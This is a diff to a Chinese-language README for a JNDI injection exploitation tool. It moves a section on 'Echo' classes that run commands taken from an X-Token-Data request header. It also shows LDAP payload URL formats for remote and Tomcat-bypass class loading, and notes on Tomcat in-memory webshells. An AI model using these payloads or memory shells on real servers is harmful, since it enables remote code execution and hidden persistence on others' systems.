@@ -4,7 +4,7 @@
 
 ```payload区分大小写```
 
-两种添加方式：
+两种注入方式：
 
 - 支持引用远程类加载方式打入（Basic路由）
 - 支持本地工厂类加载方式打入（TomcatBypass路由）
@@ -157,6 +157,10 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/command/Base64/[base64_encoded_cmd
 - 命令 `EX-ResinEcho`：Resin 命令执行回显
 - 命令 `EX-WebsphereEcho`：websphere 命令执行回显
 
+对于 Echo 类的回显，是基于在线程组中找到带有指定 Header 头部的请求、执行命令并回显的利用方式。
+
+使用时在 Header 中加入 `X-Token-Data` ，其值为待执行的命令，命令执行结果将回显在 response 中。
+
 + JNDI-Injection-Exploit 用法：
 ```
 jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-EchoClass]
@@ -260,12 +264,6 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-MemShellClass]
 6. 如果是 <font color="orange"> Tomcat Executor </font> 内存马，程序会从 Header 中的 `X-Token-Data` 中读取待执行的命令，并将执行结果在 Header `Server-token` 进行 Base64encode 回显，可以使用 `-ch "testecho"` 来指定。
 
 7. 如果是 <font color="orange"> Tomcat Upgrade </font> 内存马，需要指定 `Connection: Upgrade` 以及 `Upgrade: version.txt`，程序会从 Header 中的 `X-Token-Data` 中读取待执行的命令，并将结果放回 response 中回显，可以使用 `-u "/aaa" -ch "testecho"` 来指定。
-
-#### 2.5.2 Echo 类
-
-对于 Echo 类的回显，是基于在线程组中找到带有指定 Header 头部的请求、执行命令并回显的利用方式。
-
-使用时在 Header 中加入 `X-Token-Data` ，其值为待执行的命令，命令执行结果将回显在 response 中。
 
 #### 2.5.3 RMI 内存马
 
